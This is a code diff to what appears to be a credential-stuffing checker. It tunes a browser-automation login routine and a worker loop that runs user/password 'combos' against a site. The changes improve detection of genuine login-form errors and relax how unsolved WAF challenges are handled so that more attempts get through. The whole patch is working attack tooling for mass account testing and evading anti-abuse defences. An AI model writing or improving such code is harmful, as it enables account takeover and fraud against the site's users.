@@ -4914,22 +4914,27 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
         }"""
         _client_err_js = """() => {
             let el = document.querySelector('.content-but');
+            let formComp = null;
             while (el) {
                 if (el.__vue__ && el.__vue__.submit) {
-                    if (el.__vue__.emailerror || el.__vue__.passworderror) return true;
+                    formComp = el.__vue__;
+                    if (formComp.emailerror || formComp.passworderror) return true;
                     break;
                 }
                 el = el.parentElement;
             }
-            const btnEl = document.querySelector('.content-but');
-            const pwdEl = document.querySelector('input[type="password"]');
-            if (btnEl && btnEl.classList.contains('content-but-no') && pwdEl && (pwdEl.value || '').length > 0) return true;
             const errEls = document.querySelectorAll('.error-tip, .el-form-item__error, .el-message--error');
             for (const errEl of errEls) {
                 const cs = getComputedStyle(errEl);
                 if (errEl.getBoundingClientRect().width > 0 && cs.display !== 'none' && cs.visibility !== 'hidden' && (errEl.textContent || '').trim().length > 0) {
                     return true;
                 }
+            }
+            // Only fall back to .content-but-no if Vue form isn't mounted at all; otherwise formComp/error-tip is authoritative.
+            if (!formComp) {
+                const btnEl = document.querySelector('.content-but');
+                const pwdEl = document.querySelector('input[type="password"]');
+                if (btnEl && btnEl.classList.contains('content-but-no') && pwdEl && (pwdEl.value || '').length > 0) return true;
             }
             return false;
         }"""
@@ -4993,6 +4998,13 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     if (not getattr(page, '_obv_warmed', False)) and hasattr(page, 'wait_for_load_state'):
                         with contextlib.suppress(Exception):
                             await page.wait_for_load_state('networkidle', timeout=5000)
+                        for _ in range(15):
+                            try:
+                                if await page.evaluate("() => { let el = document.querySelector('.content-but'); while(el){ if(el.__vue__ && el.__vue__.submit) return true; el=el.parentElement; } return false; }"):
+                                    break
+                            except Exception:
+                                break
+                            await asyncio.sleep(0.1)
                     await email_input.fill(user)
                     await pwd_input.fill(passw)
                     await asyncio.sleep(0.05)
@@ -5000,8 +5012,15 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     if btn:
                         _cls = (await btn.get_attribute('class')) or ''
                         if 'content-but-no' in _cls:
-                            page._obv_warmed = True
-                            return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
+                            _has_real_fmt_err = False
+                            try:
+                                _has_real_fmt_err = bool(await page.evaluate(_client_err_js))
+                            except Exception:
+                                _has_real_fmt_err = True
+                            if _has_real_fmt_err:
+                                with contextlib.suppress(Exception):
+                                    page._obv_warmed = True
+                                return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
                         try:
                             await btn.click(timeout=3000)
                         except Exception:
@@ -8037,7 +8056,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             ctx_waf_hits += 1
                             ctx_ok_streak = 0
                         _is_waf_blk = (err_msg == 'waf_ip_blocked')
-                        _hard_waf = (err_msg == 'waf_challenge_unsolved')
+                        _hard_waf = (err_msg == 'waf_challenge_unsolved') and not (
+                            _use_cdp_def and ctx_accts >= 1 and _acct_retries[retry_key] < 2 and ctx_waf_hits < 2
+                        )
                         _is_post_405 = (err_msg == 'waf_post_405')
                         _repeat_405 = False
                         _waf_blk_deferred = False
